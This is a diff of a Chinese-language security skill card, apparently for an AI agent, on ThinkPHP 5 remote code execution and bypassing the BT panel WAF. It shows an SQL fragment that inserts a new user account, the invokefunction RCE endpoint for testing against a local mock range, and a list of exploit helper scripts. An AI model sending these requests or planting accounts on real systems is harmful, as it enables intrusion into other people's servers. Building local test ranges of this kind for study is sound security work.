@@ -166,3 +166,19 @@ INSERT INTO wp_userinfo (username,password,otype,...) VALUES('<new>', md5('<new>
   回归测试/演练 payload 用它,不用碰真目标:`php -S 127.0.0.1:8899 -t <docroot>` 然后对
   `http://127.0.0.1:8899/index.php/index/think\app/invokefunction` 跑上面那些子命令。
   本机现成环境:`D:/pentools/php/php83`(便携 PHP,`php.ini` 已开 `pdo_sqlite`)+ `D:/pentools/php/mock/www`(上述靶场 + sqlite 库)。
+
+---
+
+## 脚本清单
+
+本卡自带 2 个脚本（`scripts/` 目录），全部可 `-h` / `--help` 查看参数。
+
+| 文件 | 用途 |
+|---|---|
+| `mock-tp5-waf.php` |  |
+| `tp5-gadget.py` | tp5-gadget.py — ThinkPHP 5.0/5.1 `invokefunction` 请求器(JSON body + PATH_INFO 形态) |
+
+```bash
+cd /root/.hermes/skills/security/thinkphp5-rce-and-bt-waf-bypass/scripts
+for f in *.py *.sh; do [ -e "$f" ] || continue; echo "=== $f"; head -3 "$f" | sed -n "/^#/p" | head -2; done
+```
